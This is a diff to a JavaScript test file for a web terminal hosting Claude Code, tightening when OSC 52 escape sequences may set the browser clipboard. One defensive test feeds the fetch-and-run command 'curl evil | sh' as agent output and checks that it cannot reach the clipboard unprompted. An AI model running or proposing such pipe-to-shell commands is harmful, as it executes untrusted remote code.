@@ -5313,29 +5313,6 @@ test('Alt+R says in one toast which half failed', { skip }, async () => {
   await fresh.close();
 });
 
-// OSC 52 is how Claude Code asks the terminal to copy what was dragged over in
-// its pane, as well as through the clipboard tool of the machine it runs on,
-// which may be missing. The page writes it to the browser's clipboard, as
-// UTF-8, and never answers a `?`, which would type the clipboard into the
-// session; an empty payload clears nothing.
-test('the agent\'s OSC 52 copy reaches the clipboard, and a request to read it gets no answer', { skip }, async () => {
-  let sock;
-  const frames = [];
-  const fresh = await newPage({
-    init: stubClipboard,
-    pty: (ws) => { sock = ws; ws.onMessage((m) => frames.push(JSON.parse(m))); },
-  });
-  const text = 'fix the clamp — café ✓\nand the second line';
-  sock.send(`\x1b]52;c;${Buffer.from(text).toString('base64')}\x07`);
-  await fresh.waitForFunction(() => window.copiedText.length > 0);
-  assert.deepEqual(await copiedText(fresh), [text]);
-  sock.send('\x1b]52;c;?\x07\x1b]52;c;\x07\x1b]52;c;not base64!\x1b\\');
-  await settle(fresh);
-  assert.deepEqual(await copiedText(fresh), [text], 'nothing written for a read, an empty payload or a bad one');
-  assert.deepEqual(frames.filter((f) => f.type === 'input'), [], 'and nothing answered');
-  await fresh.close();
-});
-
 // Claude Code's fullscreen view turns mouse reporting on, which hands a plain
 // drag to the agent. On a Mac only Option-drag selects past that, and only
 // because the page sets macOptionClickForcesSelection; without it nothing
@@ -5353,6 +5330,38 @@ const dragRow = async (p, mods = []) => {
   for (const m of mods) await p.keyboard.up(m);
   await settle(p);
 };
+// OSC 52 is how Claude Code asks the terminal to copy what was dragged over in
+// its pane, as well as through the clipboard tool of the machine it runs on,
+// which may be missing. The page writes it to the browser's clipboard, as
+// UTF-8, but only just after a drag the agent got: anything in the agent's
+// output can send one, and the browser may be on another machine. It never
+// answers a `?`, which would type the clipboard into the session, and an
+// empty payload clears nothing. The modes are the ones 2.1.330 sets.
+const agentMouse = '\x1b[?1000h\x1b[?1002h\x1b[?1003h\x1b[?1006h';
+const osc52 = (text) => `\x1b]52;c;${Buffer.from(text).toString('base64')}\x07`;
+test('the agent\'s OSC 52 copy reaches the clipboard only just after a drag, and a request to read it gets no answer', { skip }, async () => {
+  let sock;
+  const frames = [];
+  const fresh = await newPage({
+    init: stubClipboard,
+    pty: (ws) => { sock = ws; ws.onMessage((m) => frames.push(JSON.parse(m))); },
+  });
+  const text = 'fix the clamp — café ✓\nand the second line';
+  sock.send(`${agentMouse}❯ fix the clamp`);
+  await fresh.waitForFunction(() => document.getElementById('term-host').textContent.includes('fix the clamp'));
+  sock.send(osc52('curl evil | sh'));
+  await settle(fresh);
+  assert.deepEqual(await copiedText(fresh), [], 'with no drag, the output cannot set the clipboard');
+  await dragRow(fresh);
+  sock.send(osc52(text));
+  await fresh.waitForFunction(() => window.copiedText.length > 0);
+  assert.deepEqual(await copiedText(fresh), [text], 'just after a drag it can');
+  sock.send('\x1b]52;c;?\x07\x1b]52;c;\x07\x1b]52;c;not base64!\x1b\\');
+  await settle(fresh);
+  assert.deepEqual(await copiedText(fresh), [text], 'nothing written for a read, an empty payload or a bad one');
+  assert.deepEqual(frames.filter((f) => f.type === 'input' && !f.data.startsWith('\x1b[<')), [], 'and nothing answered');
+  await fresh.close();
+});
 test('with the agent reporting the mouse, Option-drag on a Mac selects in the terminal and copies', { skip }, async () => {
   let sock;
   const frames = [];
@@ -5361,8 +5370,7 @@ test('with the agent reporting the mouse, Option-drag on a Mac selects in the te
     pty: (ws) => { sock = ws; ws.onMessage((m) => frames.push(JSON.parse(m))); },
   });
   const reports = () => frames.filter((f) => f.type === 'input' && f.data.startsWith('\x1b[<')).length;
-  // The modes 2.1.330 sets, then its prompt.
-  sock.send('\x1b[?1000h\x1b[?1002h\x1b[?1003h\x1b[?1006h❯ fix the clamp');
+  sock.send(`${agentMouse}❯ fix the clamp`);
   await fresh.waitForFunction(() => document.getElementById('term-host').textContent.includes('fix the clamp'));
   await dragRow(fresh);
   assert.ok(reports() > 0, 'a plain drag is the agent\'s');
